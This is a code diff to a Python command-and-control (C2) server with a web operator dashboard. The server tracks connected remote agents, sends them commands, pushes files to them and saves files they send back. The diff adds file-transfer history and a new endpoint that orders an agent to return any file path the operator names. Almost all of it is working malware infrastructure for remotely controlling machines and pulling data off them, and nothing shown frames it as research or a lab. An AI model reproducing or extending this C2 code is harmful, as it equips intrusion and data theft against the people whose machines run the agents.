@@ -1,10 +1,9 @@
 #!/usr/bin/env python3
-"""Python multi-agent C2 server + full web operator dashboard."""
+"""Python multi-agent C2 server + web operator dashboard."""
 import asyncio
 import base64
 import json
 import logging
-import os
 import struct
 import ssl
 import threading
@@ -18,7 +17,7 @@ log = logging.getLogger("c2")
 
 sessions = {}
 outputs = defaultdict(list)
-screenshots = defaultdict(list)
+file_history = defaultdict(list)
 downloads = {}
 loop = None
 DL_DIR = Path("downloads")
@@ -52,12 +51,15 @@ async def handle_agent(reader, writer):
                 if b64 and aid:
                     raw = base64.b64decode(b64)
                     name = frame.get("filename") or f"{aid}_{int(time.time())}.bin"
+                    name = name.replace("\\", "_").replace("/", "_").replace(":", "_")
                     path = DL_DIR / name
                     path.write_bytes(raw)
                     downloads[name] = str(path)
-                    if "screenshot" in (frame.get("output") or ""):
-                        screenshots[aid].append({"name": name, "ts": time.strftime("%H:%M:%S")})
-                    out = f"file saved: {name} ({len(raw)} bytes)"
+                    file_history[aid].append({
+                        "dir": "DOWN", "name": name, "remote": frame.get("filename", name),
+                        "status": "ok", "ts": time.strftime("%H:%M:%S"), "size": len(raw)
+                    })
+                    out = f"download ok: {name} ({len(raw)} bytes)"
                 if aid:
                     outputs[aid].append({"ts": time.strftime("%H:%M:%S"), "cmd": "result", "out": out})
                     if len(outputs[aid]) > 200:
@@ -91,7 +93,7 @@ async def dispatch(agent_id, mode, cmd="", extra=None):
         frame.update(extra)
     await send_frame(sessions[agent_id]["writer"], frame)
     outputs[agent_id].append({"ts": time.strftime("%H:%M:%S"), "cmd": f"{mode} {cmd}", "out": "(pending)"})
-    log.info(f"sent {frame} to {agent_id}")
+    log.info(f"sent {mode} to {agent_id}")
     return True
 
 async def cli():
@@ -146,9 +148,9 @@ def start_web(port=8080):
     def api_output(aid):
         return jsonify(outputs.get(aid, []))
 
-    @app.route("/api/screenshots/<aid>")
-    def api_shots(aid):
-        return jsonify(screenshots.get(aid, []))
+    @app.route("/api/files/<aid>")
+    def api_files_agent(aid):
+        return jsonify(file_history.get(aid, []))
 
     @app.route("/api/command", methods=["POST"])
     def api_command():
@@ -168,14 +170,29 @@ def start_web(port=8080):
         remote = request.form.get("remote", "upload.bin")
         f = request.files.get("file")
         if not aid or aid not in sessions or not f:
-            return jsonify({"ok": False}), 400
+            return jsonify({"ok": False, "error": "bad request"}), 400
         data = f.read()
         b64 = base64.b64encode(data).decode()
         if loop and loop.is_running():
             asyncio.run_coroutine_threadsafe(
                 dispatch(aid, "upload", remote, {"chunk_b64": b64, "filename": remote, "done": True}), loop
             )
+        file_history[aid].append({
+            "dir": "UP", "name": f.filename, "remote": remote,
+            "status": "sent", "ts": time.strftime("%H:%M:%S"), "size": len(data)
+        })
         return jsonify({"ok": True, "size": len(data)})
+
+    @app.route("/api/download", methods=["POST"])
+    def api_download():
+        data = request.get_json(force=True)
+        aid = data.get("agent_id")
+        path = data.get("path", "")
+        if not aid or aid not in sessions or not path:
+            return jsonify({"ok": False}), 400
+        if loop and loop.is_running():
+            asyncio.run_coroutine_threadsafe(dispatch(aid, "download", path), loop)
+        return jsonify({"ok": True})
 
     @app.route("/api/downloads/<name>")
     def api_dl(name):
@@ -183,10 +200,6 @@ def start_web(port=8080):
         if not p or not Path(p).is_file():
             return "not found", 404
         return send_file(p, as_attachment=True)
-
-    @app.route("/api/files")
-    def api_files():
-        return jsonify([{"name": n, "size": Path(p).stat().st_size} for n, p in downloads.items() if Path(p).is_file()])
 
     print(f"dashboard http://127.0.0.1:{port}")
     app.run(host="127.0.0.1", port=port, threaded=True, use_reloader=False)
